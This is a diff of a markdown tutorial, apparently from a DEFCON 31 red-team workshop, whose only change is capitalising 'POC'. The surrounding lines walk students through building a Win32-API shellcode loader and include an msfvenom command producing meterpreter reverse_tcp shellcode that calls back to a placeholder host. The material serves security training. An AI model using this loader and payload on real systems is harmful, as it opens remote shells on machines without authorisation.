@@ -9,8 +9,8 @@ The **code template** for this tutorial can be found [**here**](https://github.c
 ### Build Win32-API Loader
 | Task Nr. | Task Description |
 | :---:    | ---              |
-| 1         | Download the Win32-API Loader poc for this chapter.                 |
-| 2         | The code in the poc is partially complete. Following the instructions in this playbook, the student's task is to complete the code. They must use the code provided for the four Windows APIs and place them in the correct order in the code.                 |
+| 1         | Download the Win32-API Loader POC for this chapter.                 |
+| 2         | The code in the POC is partially complete. Following the instructions in this playbook, the student's task is to complete the code. They must use the code provided for the four Windows APIs and place them in the correct order in the code.                 |
 | 3         | Then you have to create the meterpreter shellcode, paste it into the loader and compile the loader. |
 | 4         | Create and run a staged x64 meterpreter listener using msfconsole.                 |
 | 5         | Run your compiled .exe and check that a stable command and control channel opens.                  |
@@ -103,7 +103,7 @@ And by using the Windows API ``WaitForSingleObject`` we need to make sure that t
 </details>    
 
 #### `Task`    
-Your task now is to complete the Win32 API loader poc by using the following code for the required Windows APIs. Remember that a correct order is required, allocate memory, copy shellcode into memory, execute in a new thread, and wait to exit the main thread until the new thread has been created.
+Your task now is to complete the Win32 API loader POC by using the following code for the required Windows APIs. Remember that a correct order is required, allocate memory, copy shellcode into memory, execute in a new thread, and wait to exit the main thread until the new thread has been created.
 <details>
     <summary>Code </summary>
     
@@ -141,7 +141,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IPv4_Redirector_or_IPv4_Ka
 <img width="696" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/1867f9bb-96d5-4335-b7de-8c4ebd97d7a2">
 </p>
     
-The shellcode can then be copied into the Win32-API Loader poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.
+The shellcode can then be copied into the Win32-API Loader POC by replacing the placeholder at the unsigned char, and the POC can be compiled as an x64 release.
 <p align="center">
 <img width="479" alt="image" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/dc893b2f-b919-4a82-a2e7-3b0d5b4f9b1f">
 </p>
